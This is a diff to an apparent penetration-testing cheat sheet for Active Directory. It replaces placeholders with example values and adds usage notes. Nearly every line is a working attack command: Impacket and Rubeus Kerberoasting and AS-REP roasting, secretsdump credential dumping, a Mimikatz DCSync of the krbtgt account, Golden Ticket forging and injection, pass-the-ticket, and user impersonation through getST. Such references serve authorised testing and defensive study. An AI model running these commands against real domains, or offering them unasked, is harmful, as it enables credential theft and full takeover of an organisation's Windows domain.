@@ -36,6 +36,8 @@ layout:
 Active Directory is Microsoft's identity and policy platform for Windows domains. Its Kerberos tickets, directory permissions, and trust relationships create paths that can be mapped and assessed from a domain foothold.
 {% endhint %}
 
+Replace `domain.com`, example identities, `192.0.2.20`, and uppercase hash or ticket values with the matching domain data. Impacket examples assume the named scripts are available locally; Rubeus and Mimikatz commands run from their executable directory. LDAP anonymous searches can be denied, and AD PowerShell cmdlets require the ActiveDirectory module. Replication, ticket impersonation, and remote execution each require the relevant account permissions and target configuration.
+
 <details open>
 
 <summary>Domain Enumeration</summary>
@@ -54,7 +56,7 @@ net group "Domain Admins" /domain
 
 {% code title="Identify domain controllers" overflow="wrap" %}
 ```powershell
-nltest /dclist:<domain>
+nltest /dclist:domain.com
 ```
 {% endcode %}
 
@@ -72,7 +74,7 @@ Get-ADGroupMember "Domain Admins" | Select Name,SamAccountName
 
 {% code title="Query user objects over LDAP" overflow="wrap" %}
 ```bash
-ldapsearch -H ldap://<DC_IP> -x -b "dc=domain,dc=com" "(objectClass=user)" sAMAccountName
+ldapsearch -H ldap://192.0.2.20 -x -b "dc=domain,dc=com" "(objectClass=user)" sAMAccountName
 ```
 {% endcode %}
 
@@ -90,13 +92,13 @@ bloodhound-python -u user -p pass -d domain.com -c All --zip
 
 {% code title="Request service-ticket hashes with Impacket" overflow="wrap" %}
 ```bash
-python3 GetUserSPNs.py domain.com/user:password -dc-ip <DC_IP> -request
+python3 GetUserSPNs.py domain.com/user:password -dc-ip 192.0.2.20 -request
 ```
 {% endcode %}
 
 {% code title="Export Kerberos service-ticket hashes" overflow="wrap" %}
 ```powershell
-Rubeus.exe kerberoast /outfile:hashes.txt
+.\Rubeus.exe kerberoast /outfile:hashes.txt
 ```
 {% endcode %}
 
@@ -114,13 +116,13 @@ hashcat -m 13100 -a 0 hashes.txt rockyou.txt
 
 {% code title="Request AS-REP material without credentials" overflow="wrap" %}
 ```bash
-python3 GetNPUsers.py domain.com/ -dc-ip <DC_IP> -usersfile users.txt -no-pass
+python3 GetNPUsers.py domain.com/ -dc-ip 192.0.2.20 -usersfile users.txt -no-pass
 ```
 {% endcode %}
 
 {% code title="Export accounts without pre-authentication" overflow="wrap" %}
 ```powershell
-Rubeus.exe asreproast /outfile:asrep_hashes.txt
+.\Rubeus.exe asreproast /outfile:asrep_hashes.txt
 ```
 {% endcode %}
 
@@ -162,13 +164,13 @@ python3 wmiexec.py -hashes :NTLM_HASH domain/user@target
 
 {% code title="Retrieve domain credential material with Impacket" overflow="wrap" %}
 ```bash
-python3 secretsdump.py domain/user:pass@<DC_IP>
+python3 secretsdump.py domain/user:pass@192.0.2.20
 ```
 {% endcode %}
 
 {% code title="Request the KRBTGT account through DCSync" overflow="wrap" %}
 ```powershell
-mimikatz # lsadump::dcsync /domain:domain.com /user:krbtgt
+.\mimikatz.exe "lsadump::dcsync /domain:domain.com /user:krbtgt" "exit"
 ```
 {% endcode %}
 
@@ -180,25 +182,25 @@ mimikatz # lsadump::dcsync /domain:domain.com /user:krbtgt
 
 {% code title="Create and inject a Golden Ticket" overflow="wrap" %}
 ```powershell
-mimikatz # kerberos::golden /user:Administrator /domain:domain.com /sid:<SID> /krbtgt:<NTLM> /ptt
+.\mimikatz.exe "kerberos::golden /user:Administrator /domain:domain.com /sid:DOMAIN_SID /krbtgt:KRBTGT_NTLM_HASH /ptt" "exit"
 ```
 {% endcode %}
 
 {% code title="Load an existing Kerberos ticket" overflow="wrap" %}
 ```powershell
-mimikatz # kerberos::ptt ticket.kirbi
+.\mimikatz.exe "kerberos::ptt ticket.kirbi" "exit"
 ```
 {% endcode %}
 
 {% code title="Inject a base64-encoded ticket with Rubeus" overflow="wrap" %}
 ```powershell
-Rubeus.exe ptt /ticket:<base64_ticket>
+.\Rubeus.exe ptt /ticket:BASE64_TICKET
 ```
 {% endcode %}
 
 {% code title="Request a service ticket while impersonating a user" overflow="wrap" %}
 ```bash
-python3 getST.py -spn cifs/<target> -impersonate Administrator domain.com/user:pass
+python3 getST.py -spn cifs/server.domain.com -impersonate Administrator domain.com/user:pass
 ```
 {% endcode %}
 
